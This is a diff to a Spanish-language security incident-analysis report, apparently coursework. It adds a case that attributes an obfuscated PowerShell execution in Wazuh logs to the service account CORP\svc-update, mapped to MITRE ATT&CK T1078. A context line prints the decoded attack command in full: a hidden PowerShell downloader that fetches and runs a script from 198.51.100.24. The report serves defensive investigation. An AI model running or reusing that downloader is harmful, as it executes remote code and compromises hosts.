@@ -169,6 +169,13 @@ Este módulo aborda la gestión integral de alertas e incidentes de seguridad de
   IEX (New-Object System.Net.WebClient).DownloadString('[http://198.51.100.24/defender/deploy-definitions.ps1](http://198.51.100.24/defender/deploy-definitions.ps1)'); Start-Process powershell -ArgumentList '-NoProfile -WindowStyle Hidden -File C:\Windows\Temp\deploy-definitions.ps1'
 ![Registro del comando PowerShell codificado en logs-wazuh.zip](./Evidencias/10-wazuh-log-powershell-1.png)
 ![Decodificación del comando PowerShell en Base64 mediante CyberChef mostrando la IP 198.51.100.24](./Evidencias/10-wazuh-log-powershell-2.png)
+
+### Caso 11: Atribución de cuenta de dominio en la ejecución de PowerShell ofuscado (`CORP\svc-update`)
+
+* **Fuente analizada:** Registros de eventos de seguridad exportados desde **Wazuh** (`logs-wazuh.zip`).
+* **Análisis técnico:** Continuando con la investigación del comando de **PowerShell** codificado en Base64 localizado en **`logs-wazuh.zip`**, se inspeccionaron los metadatos de contexto de seguridad del evento (`SubjectUserName` / `SubjectDomainName` o `User`) para atribuir la ejecución a una identidad específica dentro del directorio activo. El análisis confirmó que el proceso fue lanzado bajo el contexto de la cuenta de servicio **`CORP\svc-update`**. Identificar que una cuenta destinada a tareas de actualización de software (`svc-update`) está ejecutando descargadores ocultos de PowerShell evidencia un probable compromiso de credenciales de servicio (*Valid Accounts* — **MITRE ATT&CK `T1078`**), lo que exige aislar la cuenta, rotar su contraseña de inmediato y auditar todos los equipos donde tenga privilegios de inicio de sesión o ejecución.
+
+![Atribución de usuario CORP\svc-update en los registros de Wazuh](./Evidencias/11-wazuh-usuario-powershell-corp-svc-update.png)
 ---
 
 ## 12. Conocimientos adquiridos
